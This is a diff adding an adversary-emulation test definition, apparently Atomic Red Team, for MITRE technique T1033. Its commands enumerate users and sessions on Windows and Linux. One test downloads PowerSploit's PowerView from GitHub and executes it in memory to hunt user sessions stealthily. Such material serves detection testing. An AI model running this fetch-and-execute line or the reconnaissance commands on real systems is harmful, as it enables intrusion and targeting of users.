@@ -1,0 +1,49 @@
+{
+  "ID": "T1033",
+  "Title": "System Owner/User Discovery",
+  "Description": "This technique identifies the primary user, logged-in users, or owner of a system.",
+  "atomic_tests": [
+    {
+      "title": "System Owner/User Discovery",
+      "auto_generated_guid": "4c4959bf-addf-4b4a-be86-8d09cc1857aa",
+      "description": "Uses whoami, wmic, quser, and qwinsta to identify system users and active sessions on Windows.",
+      "command": "cmd.exe /C whoami\nwmic useraccount get /ALL\nquser /SERVER:\"#{computer_name}\"\nquser\nqwinsta.exe /server:#{computer_name}\nqwinsta.exe\nfor /F \"tokens=1,2\" %i in ('qwinsta /server:#{computer_name} ^| findstr \"Active Disc\"') do @echo %i | find /v \"#\" | find /v \"console\" || echo %j > computers.txt\n@FOR /F %n in (computers.txt) DO @FOR /F \"tokens=1,2\" %i in ('qwinsta /server:%n ^| findstr \"Active Disc\"') do @echo %i | find /v \"#\" | find /v \"console\" || echo %j > usernames.txt"
+    },
+    {
+      "title": "System Owner/User Discovery",
+      "auto_generated_guid": "2a9b677d-a230-44f4-ad86-782df1ef108c",
+      "description": "Uses users, w, and who to identify logged-in users on Linux/Unix.",
+      "command": "users\nw\nwho"
+    },
+    {
+      "title": "Find computers where user has session - Stealth mode (PowerView)",
+      "auto_generated_guid": "29857f27-a36f-4f7e-8084-4557cd6207ca",
+      "description": "Downloads PowerView and uses Invoke-UserHunter in stealth mode to find computers where a target user has an active session.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (IWR 'https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1' -UseBasicParsing); Invoke-UserHunter -Stealth -Verbose"
+    },
+    {
+      "title": "User Discovery With Env Vars PowerShell Script",
+      "auto_generated_guid": "dcb6cdee-1fb0-4087-8bf8-88cfd136ba51",
+      "description": "Uses PowerShell environment variables to identify the currently logged-in user and writes the result to a file.",
+      "command": "[System.Environment]::UserName | Out-File -FilePath .\\CurrentactiveUser.txt \n$env:UserName | Out-File -FilePath .\\CurrentactiveUser.txt -Append"
+    },
+    {
+      "title": "GetCurrent User with PowerShell Script",
+      "auto_generated_guid": "1392bd0f-5d5a-429e-81d9-eb9d4d4d5b3b",
+      "description": "Uses the WindowsIdentity .NET class's GetCurrent method to identify the logged-in user and writes the result to a file.",
+      "command": "[System.Security.Principal.WindowsIdentity]::GetCurrent() | Out-File -FilePath .\\CurrentUserObject.txt"
+    },
+    {
+      "title": "System Discovery - SocGholish whoami",
+      "auto_generated_guid": "3d257a03-eb80-41c5-b744-bb37ac7f65c7",
+      "description": "Runs whoami /all and writes the output to a randomly named temp file, replicating SocGholish's system discovery behavior.",
+      "command": "$TokenSet = @{\n  U = [Char[]]'ABCDEFGHIJKLMNOPQRSTUVWXYZ'\n  N = [Char[]]'0123456789'\n}\n$Upper = Get-Random -Count 5 -InputObject $TokenSet.U\n$Number = Get-Random -Count 5 -InputObject $TokenSet.N\n$StringSet = $Upper + $Number\n$rad = (Get-Random -Count 5 -InputObject $StringSet) -join ''\n$file = \"rad\" + $rad + \".tmp\"\n\nwhoami.exe /all >> #{output_path}\\$file"
+    },
+    {
+      "title": "System Owner/User Discovery Using Command Prompt",
+      "auto_generated_guid": "ba38e193-37a6-4c41-b214-61b33277fe36",
+      "description": "Uses native command prompt utilities to identify the current user, domain, and other logged-in users, writing the results to a file.",
+      "command": "set file=#{output_file_path}\\user_info_%random%.tmp\necho Username: %USERNAME% > %file%\necho User Domain: %USERDOMAIN% >> %file%\nnet users >> %file%\nquery user >> %file%"
+    }
+  ]
+}
